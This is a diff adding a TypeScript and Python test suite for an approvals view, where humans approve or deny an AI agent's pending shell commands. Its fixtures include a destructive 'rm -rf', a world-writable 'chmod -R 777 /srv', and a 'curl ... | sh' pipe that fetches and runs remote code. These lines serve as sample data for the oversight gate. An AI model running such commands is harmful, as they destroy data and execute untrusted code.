@@ -1,0 +1,298 @@
+import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
+import { execFileSync, spawnSync } from "node:child_process";
+import path from "node:path";
+
+// The python3 half starts a real process: vitest's 5 s default is not enough on
+// a loaded CI runner (src/tests/unit/test-timeout-hygiene.test.ts).
+vi.setConfig({ testTimeout: 30_000, hookTimeout: 30_000 });
+
+// TASK-3701: Hermes' pending tool approvals in the Approvals view. The TS half
+// is the mirror the plugin reports into and the adapter the view calls; the
+// "transport" is the plugin's report (reportHermesExecApprovals), driven here
+// the way exec_approvals.py drives it. The python half drives the SHIPPED
+// plugin module against a stand-in for Hermes' approval.gate.
+
+let harness: "openclaw" | "hermes" = "hermes";
+vi.mock("@/lib/harness", () => ({ getActiveHarness: vi.fn(async () => harness) }));
+
+import {
+  HERMES_ANSWER_TIMEOUT_MS,
+  HERMES_REPORT_STALE_MS,
+  answerHermesExecApproval,
+  listHermesExecApprovals,
+  reportHermesExecApprovals,
+  resetHermesApprovalMirrorForTests,
+} from "@/lib/hermes-approvals";
+
+const GATEWAY = "a".repeat(32);
+const DASHBOARD = "b".repeat(32);
+const REQ = "0123456789abcdef0123456789abcdef";
+
+function row(overrides: Record<string, unknown> = {}) {
+  const now = Date.now();
+  return {
+    id: REQ,
+    platform: "telegram",
+    profile: "default",
+    command: "rm -rf /tmp/build",
+    description: "delete in root path",
+    createdAt: now - 5_000,
+    expiresAt: now + 295_000,
+    ...overrides,
+  };
+}
+
+/** Let the adapter's awaits (harness read) run, so its answer is waiting for the plugin. */
+async function settle() {
+  for (let i = 0; i < 5; i++) await Promise.resolve();
+}
+
+beforeEach(() => {
+  harness = "hermes";
+  resetHermesApprovalMirrorForTests();
+});
+
+afterEach(() => {
+  vi.useRealTimers();
+});
+
+describe("listHermesExecApprovals", () => {
+  it("maps a reported approval to a row of the view", async () => {
+    const r = row();
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [r], results: [] });
+    expect(await listHermesExecApprovals()).toEqual([
+      {
+        source: "hermes-exec",
+        id: REQ,
+        agent: "Hermes · Telegram",
+        action: "rm -rf /tmp/build",
+        detail: "rm -rf /tmp/build\n\ndelete in root path",
+        createdAt: r.createdAt,
+        expiresAt: r.expiresAt,
+      },
+    ]);
+  });
+
+  it("keeps the action to one line, names a non-default profile, and lists every process oldest first", async () => {
+    const now = Date.now();
+    reportHermesExecApprovals({
+      origin: GATEWAY,
+      rows: [row({ id: "newer", command: "curl https://example.invalid/x.sh | sh\necho done", createdAt: now - 1_000 })],
+    });
+    reportHermesExecApprovals({
+      origin: DASHBOARD,
+      rows: [row({ id: "older", platform: "", profile: "staff-a", description: "", createdAt: now - 9_000, expiresAt: null })],
+    });
+    const rows = await listHermesExecApprovals();
+    expect(rows.map((r) => r.id)).toEqual(["older", "newer"]);
+    expect(rows[0]).toMatchObject({ agent: "Hermes (staff-a)", detail: "rm -rf /tmp/build", expiresAt: null });
+    expect(rows[1]).toMatchObject({
+      action: "curl https://example.invalid/x.sh | sh",
+      detail: "curl https://example.invalid/x.sh | sh\necho done\n\ndelete in root path",
+    });
+  });
+
+  it("returns [] when Hermes is not the active harness", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    harness = "openclaw";
+    expect(await listHermesExecApprovals()).toEqual([]);
+  });
+
+  it("drops a row past its deadline and a process that stopped reporting", async () => {
+    const now = Date.now();
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row({ id: "expired", expiresAt: now - 1 })] });
+    reportHermesExecApprovals({ origin: DASHBOARD, rows: [row({ id: "gone" })] }, now - HERMES_REPORT_STALE_MS - 1);
+    expect(await listHermesExecApprovals()).toEqual([]);
+  });
+
+  it("takes a row away when the next report no longer holds it (answered in Telegram or the dashboard)", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    expect(await listHermesExecApprovals()).toHaveLength(1);
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [] });
+    expect(await listHermesExecApprovals()).toEqual([]);
+  });
+
+  it("refuses what is not a report and drops malformed rows", () => {
+    expect(reportHermesExecApprovals(null)).toBeNull();
+    expect(reportHermesExecApprovals({ origin: "not hex", rows: [] })).toBeNull();
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: "x" })).toBeNull();
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [{ id: "bad id!", command: "x", createdAt: 1 }, { id: "ok" }] })).toEqual({ answers: [] });
+  });
+});
+
+describe("answerHermesExecApproval", () => {
+  async function answerThroughPlugin(choice: "approve" | "reject") {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    const answer = answerHermesExecApproval(REQ, choice);
+    await settle();
+    // The plugin's next report picks the answer up …
+    const handed = reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    // … carries it out with Hermes' resolve, and says so with the next one.
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [], results: [{ id: REQ, resolved: true }] });
+    return { handed, result: await answer };
+  }
+
+  it("approve is Hermes' `once`", async () => {
+    const { handed, result } = await answerThroughPlugin("approve");
+    expect(handed).toEqual({ answers: [{ id: REQ, choice: "once" }] });
+    expect(result).toEqual({ ok: true, already: false });
+    expect(await listHermesExecApprovals()).toEqual([]);
+  });
+
+  it("reject is Hermes' `deny`", async () => {
+    const { handed, result } = await answerThroughPlugin("reject");
+    expect(handed).toEqual({ answers: [{ id: REQ, choice: "deny" }] });
+    expect(result).toEqual({ ok: true, already: false });
+  });
+
+  it("never hands the plugin `always` or `session`", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    for (const choice of ["always", "session", "once", "deny"]) {
+      // @ts-expect-error — what a caller outside the contract might send
+      expect(await answerHermesExecApproval(REQ, choice)).toMatchObject({ ok: false, status: 400, code: "invalid_choice" });
+    }
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] })).toEqual({ answers: [] });
+  });
+
+  it("an approval answered elsewhere before the plugin took the answer is already:true, and the answer is never carried out", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    const answer = answerHermesExecApproval(REQ, "approve");
+    await settle();
+    // Telegram's /approve got there first: the queue no longer holds it.
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [] })).toEqual({ answers: [] });
+    expect(await answer).toEqual({ ok: true, already: true });
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] })).toEqual({ answers: [] });
+  });
+
+  it("a request Hermes' resolve no longer finds is already:true", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    const answer = answerHermesExecApproval(REQ, "reject");
+    await settle();
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [], results: [{ id: REQ, resolved: false }] });
+    expect(await answer).toEqual({ ok: true, already: true });
+  });
+
+  it("an unknown, expired or non-Hermes approval is already:true with nothing handed out", async () => {
+    expect(await answerHermesExecApproval("unknown", "approve")).toEqual({ ok: true, already: true });
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row({ expiresAt: Date.now() - 1 })] });
+    expect(await answerHermesExecApproval(REQ, "approve")).toEqual({ ok: true, already: true });
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    harness = "openclaw";
+    expect(await answerHermesExecApproval(REQ, "approve")).toEqual({ ok: true, already: true });
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] })).toEqual({ answers: [] });
+  });
+
+  it("hands the answer only to the process that holds the approval", async () => {
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    reportHermesExecApprovals({ origin: DASHBOARD, rows: [row({ id: "other" })] });
+    const answer = answerHermesExecApproval(REQ, "approve");
+    await settle();
+    expect(reportHermesExecApprovals({ origin: DASHBOARD, rows: [row({ id: "other" })] })).toEqual({ answers: [] });
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] })).toEqual({ answers: [{ id: REQ, choice: "once" }] });
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [], results: [{ id: REQ, resolved: true }] });
+    expect(await answer).toEqual({ ok: true, already: false });
+  });
+
+  it("says so when Hermes never takes the answer, and does not carry it out later", async () => {
+    vi.useFakeTimers();
+    reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] });
+    const answer = answerHermesExecApproval(REQ, "approve");
+    await vi.advanceTimersByTimeAsync(HERMES_ANSWER_TIMEOUT_MS + 1);
+    expect(await answer).toEqual({ ok: false, status: 504, code: "hermes_no_answer", error: expect.any(String) });
+    expect(reportHermesExecApprovals({ origin: GATEWAY, rows: [row()] })).toEqual({ answers: [] });
+  });
+});
+
+// ── The plugin side: the shipped exec_approvals.py against a stand-in gate ──
+
+const PLUGINS_ROOT = path.join(path.resolve(__dirname, "../../.."), "scripts/hermes-plugins");
+const hasPython3 = spawnSync("python3", ["--version"], { stdio: "ignore" }).status === 0;
+const d = hasPython3 ? describe : describe.skip;
+
+/** A stand-in for Hermes' approval.gate (its queue, list and resolve), then `body`. */
+function plugin<T>(body: string): T {
+  const program = [
+    "import json, sys, threading, types",
+    "sys.path.insert(0, sys.argv[1])",
+    "gate = types.ModuleType('approval.gate')",
+    "gate._lock = threading.RLock()",
+    "KEY = 'agent:main:telegram:dm:42'",
+    "gate._gateway_queues = {KEY: [",
+    "    {'request_id': 'r1', 'command': 'rm -rf /tmp/build', 'description': 'delete in root path', 'timeout_s': 300},",
+    "    {'request_id': 'r2', 'command': 'chmod -R 777 /srv', 'description': 'world-writable', 'timeout_s': 0},",
+    "]}",
+    "calls = []",
+    "gate.pending_gateway_approval_count = lambda: sum(len(q) for q in gate._gateway_queues.values())",
+    "gate.list_gateway_approvals = lambda key: [dict(e) for e in gate._gateway_queues.get(key, [])]",
+    "def resolve_gateway_approval(key, choice, resolve_all=False, reason=None, request_id=None):",
+    "    calls.append([key, choice, request_id])",
+    "    queue = gate._gateway_queues.get(key, [])",
+    "    hit = [e for e in queue if e['request_id'] == request_id]",
+    "    for e in hit: queue.remove(e)",
+    "    return len(hit)",
+    "gate.resolve_gateway_approval = resolve_gateway_approval",
+    "context = types.ModuleType('approval.context')",
+    "context._get_session_platform = lambda: 'Telegram'",
+    "pkg = types.ModuleType('approval'); pkg.gate = gate; pkg.context = context",
+    "sys.modules.update({'approval': pkg, 'approval.gate': gate, 'approval.context': context})",
+    "from clawbox_email_directives import exec_approvals as x",
+    "x._ensure_worker = lambda: None  # no thread, no network: the round trip is proven on a board",
+    body,
+  ].join("\n");
+  return JSON.parse(execFileSync("python3", ["-c", program, PLUGINS_ROOT], { encoding: "utf-8" }));
+}
+
+d("exec_approvals.py (the Hermes plugin)", () => {
+  it("reports every pending approval of the process with its platform, deadline and Hermes request id", () => {
+    const out = plugin<{ rows: unknown[] }>(
+      [
+        "x.set_profile('default')",
+        "x.on_approval(session_key=KEY, command='rm -rf /tmp/build')",
+        "print(json.dumps({'rows': x.snapshot(2000.0)}))",
+      ].join("\n"),
+    );
+    // on_approval stamped both at its own clock; the snapshot keeps that stamp.
+    const rows = out.rows as Array<Record<string, unknown>>;
+    expect(rows.map((r) => r.id)).toEqual(["r1", "r2"]);
+    expect(rows[0]).toMatchObject({ platform: "telegram", profile: "default", command: "rm -rf /tmp/build", description: "delete in root path" });
+    expect(rows[0].expiresAt).toBe((rows[0].createdAt as number) + 300_000);
+    expect(rows[1].expiresAt).toBeNull();
+  });
+
+  it("carries out only `once` and `deny`, with Hermes' resolve keyed on the exact request", () => {
+    const out = plugin<{ results: unknown; calls: unknown; left: unknown }>(
+      [
+        "results = x.resolve([",
+        "    {'id': 'r1', 'choice': 'always'}, {'id': 'r1', 'choice': 'session'},",
+        "    {'id': 'gone', 'choice': 'once'}, {'id': 'r1', 'choice': 'once'}, {'id': 'r2', 'choice': 'deny'},",
+        "])",
+        "print(json.dumps({'results': results, 'calls': calls, 'left': gate.pending_gateway_approval_count()}))",
+      ].join("\n"),
+    );
+    expect(out.results).toEqual([
+      { id: "r1", resolved: false },
+      { id: "r1", resolved: false },
+      { id: "gone", resolved: false },
+      { id: "r1", resolved: true },
+      { id: "r2", resolved: true },
+    ]);
+    expect(out.calls).toEqual([
+      ["agent:main:telegram:dm:42", "once", "r1"],
+      ["agent:main:telegram:dm:42", "deny", "r2"],
+    ]);
+    expect(out.left).toBe(0);
+  });
+
+  it("reports nothing once the queue is empty, and forgets what it saw", () => {
+    const out = plugin<{ before: number; after: unknown[]; seen: number }>(
+      [
+        "before = len(x.snapshot(1.0))",
+        "gate._gateway_queues.clear()",
+        "print(json.dumps({'before': before, 'after': x.snapshot(2.0), 'seen': len(x._first_seen)}))",
+      ].join("\n"),
+    );
+    expect(out).toEqual({ before: 2, after: [], seen: 0 });
+  });
+});
